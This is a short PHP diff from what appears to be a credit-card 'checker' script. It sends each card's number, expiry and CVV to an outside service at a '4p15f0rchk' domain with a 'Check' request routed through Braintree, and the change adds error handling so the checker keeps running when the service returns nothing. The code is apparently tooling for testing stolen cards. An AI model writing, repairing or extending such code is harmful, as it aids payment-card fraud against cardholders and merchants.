@@ -118,9 +118,20 @@
     $json = $curl::Post('https://gfr.4p15f0rchk.work/PremiumService/',$data = 'type=Check&Card='.$cc.'|'.$mes.'|'.$ano.'|'.$cvv.'&Route=Braintree_0_5', $headers)->body;
 
     $data = json_decode($json, true);
+    
+    if (!is_array($data) || !isset($data["result"])) {
+        $data = ["result" => ["response" => "", "status" => ""]];
+    }
 
-    $response = $data["result"]["response"];
-    $status = $data["result"]["status"];
+    $response = $data["result"]["response"] ?? '';
+    $status = $data["result"]["status"] ?? '';
+    
+    if (empty($response)) {
+        $response = "Error: No response from gateway";
+    }
+    if (empty($status)) {
+        $status = "Unknown";
+    }
 
 
 
